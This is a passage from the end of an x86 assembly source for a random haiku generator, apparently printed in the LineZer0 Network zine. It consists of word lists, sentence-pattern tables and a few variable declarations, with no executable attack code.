+noun_34         db      'summer',0
+noun_35         db      'morning',0
+noun_36         db      'tree',0
+noun_37         db      'branch',0
+noun_38         db      'smoke',0
+noun_39         db      'grape',0
+noun_40         db      'rainbow',0
+noun_41         db      'blackness',0
+noun_42         db      'shade',0
+noun_43         db      'edge',0
+noun_44         db      'snowflake',0
+noun_45         db      'raindrop',0
+noun_46         db      'starling',0
+noun_47         db      'stem',0
+noun_48         db      'charcoal',0
+noun_49         db      'silence',0
+noun_50         db      'flurry',0
+noun_51         db      'trunk',0
+noun_52         db      'gnat',0
+noun_53         db      'pear',0
+noun_54         db      'strawberry',0
+noun_55         db      'breeze',0
+noun_56         db      'grass',0
+noun_57         db      'silence',0
+noun_58         db      'worm',0
+noun_59         db      'solstice',0
+noun_60         db      'rain',0
+noun_61         db      'cauliflower',0
+noun_62         db      'dawn',0
+noun_63         db      'fire',0
+noun_64         db      'splinter',0
+noun_65         db      'cedar',0
+noun_66         db      'skyline',0
+noun_67         db      'mushroom',0
+noun_68         db      'foam',0
+noun_69         db      'roar',0
+noun_70         db      'child',0
+@@nound_end     label   byte
+
+@@adjt_start    label   byte
+adjt_01         db      'reflected',0
+adjt_02         db      'calm',0
+adjt_03         db      'distant',0
+adjt_04         db      'small',0
+adjt_05         db      'shifting',0
+adjt_06         db      'long',0
+adjt_07         db      'overlooking',0
+adjt_08         db      'delicate',0
+adjt_09         db      'tiny',0
+adjt_10         db      'colorful',0
+adjt_11         db      'silent',0
+adjt_12         db      'noisy',0
+adjt_13         db      'faint',0
+adjt_14         db      'bruised',0
+adjt_15         db      'plucked',0
+adjt_16         db      'ripening',0
+adjt_17         db      'swollen',0
+adjt_18         db      'dark',0
+adjt_19         db      'new',0
+adjt_20         db      'old',0
+adjt_21         db      'brittle',0
+adjt_22         db      'steaming',0
+adjt_23         db      'decaying',0
+adjt_24         db      'single',0
+adjt_25         db      'wet',0
+adjt_26         db      'bare',0
+adjt_27         db      'bright',0
+adjt_28         db      'cold',0
+adjt_29         db      'heavy',0
+adjt_30         db      'purplish',0
+adjt_31         db      'fleeting',0
+adjt_32         db      'smooth',0
+adjt_33         db      'pale',0
+adjt_34         db      'imprisoned',0
+adjt_35         db      'lightning',0
+adjt_36         db      'frozen',0
+adjt_37         db      'cupped',0
+adjt_38         db      'dewy',0
+adjt_39         db      'shriveled',0
+adjt_40         db      'fiery',0
+adjt_41         db      'hunkered',0
+adjt_42         db      'stirring',0
+adjt_43         db      'chattering',0
+adjt_44         db      'misshapen',0
+adjt_45         db      'taut',0
+adjt_46         db      'matted',0
+adjt_47         db      'visible',0
+adjt_48         db      'wild',0
+adjt_49         db      'surprising',0
+adjt_50         db      'sudden',0
+adjt_51         db      'trembling',0
+adjt_52         db      'twisting',0
+adjt_53         db      'perfect',0
+adjt_54         db      'flashing',0
+adjt_55         db      'frosted',0
+adjt_56         db      'solemn',0
+adjt_57         db      'rising',0
+adjt_58         db      'lost',0
+adjt_59         db      'loved',0
+@@adjt_end      label   byte
+
+@@dems_start    label   byte
+dems_01         db      'this',0
+dems_02         db      'that',0
+dems_03         db      'these',0
+dems_04         db      'those',0
+@@dems_end      label   byte
+
+@@prep_start    label   byte
+prep_01         db      'of',0
+prep_02         db      'to',0
+prep_03         db      'with',0
+prep_04         db      'from',0
+prep_05         db      'in',0
+prep_06         db      'on',0
+@@prep_end      label   byte
+
+@@advb_start    label   byte
+advb_01         db      'slowly',0
+advb_02         db      'calmly',0
+advb_03         db      'soon',0
+advb_04         db      'suddenly',0
+advb_05         db      'eagerly',0
+advb_06         db      'afterward',0
+advb_07         db      'slightly',0
+advb_08         db      'toward',0
+advb_09         db      'now',0
+@@advb_end      label   byte
+
+@@artc_start    label   byte
+artc_01         db      'the',0
+artc_02         db      'a',0
+@@artc_end      label   byte
+
+@@link_start    label   byte
+link_01         db      'and',0
+link_02         db      'or',0
+@@link_end      label   byte
+
+@@verb_start    label   byte
+verb_01         db      'share',0,'shared',0,'s',0
+verb_02         db      'stop',0,'stopped',0,'s',0
+verb_03         db      'recall',0,'recalled',0,'s',0
+verb_04         db      'drive',0,'drove',0,'s',0
+verb_05         db      'chase',0,'chased',0,'s',0
+verb_06         db      'contain',0,'contained',0,'s',0
+verb_07         db      'return',0,'returned',0,'s',0
+verb_08         db      'rise',0,'rose',0,'s',0
+verb_09         db      'ripple',0,'rippled',0,'s',0
+verb_10         db      'move',0,'moved',0,'s',0
+verb_11         db      'fall',0,'fell',0,'s',0
+verb_12         db      'hang',0,'hung',0,'s',0
+verb_13         db      'miss',0,'missed',0,'es',0
+verb_14         db      'catch',0,'caught',0,'es',0
+verb_15         db      'start',0,'started',0,'s',0
+verb_16         db      'tousle',0,'tousled',0,'s',0
+verb_17         db      'pass',0,'passed',0,'es',0
+verb_18         db      'pluck',0,'plucked',0,'s',0
+verb_19         db      'blind',0,'blinded',0,'s',0
+verb_20         db      'crush',0,'crushed',0,'es',0
+verb_21         db      'awake',0,'awoke',0,'s',0
+verb_22         db      'rattle',0,'rattled',0,'s',0
+verb_23         db      'pierce',0,'pierced',0,'s',0
+@@verb_end      label   byte
+
+pattern_01      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @verb_start,offset @verb_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_02      dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @verb_start,offset @verb_end
+                dd      offset @advb_start,offset @advb_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_03      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @verb_start,offset @verb_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_04      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @verb_start,offset @verb_end
+                dd      offset @advb_start,offset @advb_end
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @dems_start,offset @dems_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_05      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @verb_start,offset @verb_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_06      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @advb_start,offset @advb_end
+                dd      offset @verb_start,offset @verb_end,0
+
+pattern_07      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_08      dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @advb_start,offset @advb_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @verb_start,offset @verb_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_09      dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @link_start,offset @link_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end,0
+
+pattern_10      dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @verb_start,offset @verb_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      offset @prep_start,offset @prep_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @noun_start,offset @noun_end
+                dd      0d0a0d0ah,0d0a0d0ah
+                dd      offset @link_start,offset @link_end
+                dd      offset @artc_start,offset @artc_end
+                dd      offset @adjt_start,offset @adjt_end
+                dd      offset @noun_start,offset @noun_end,0
+
+taboo_list      label   byte
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?
+                dd      ?,0
+
+seed            dd      ?
+word_type       dd      ?
+like_a_virgin   db      0
+plus_s          db      0
+third_sing      db      0
+                end     haiku_start
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
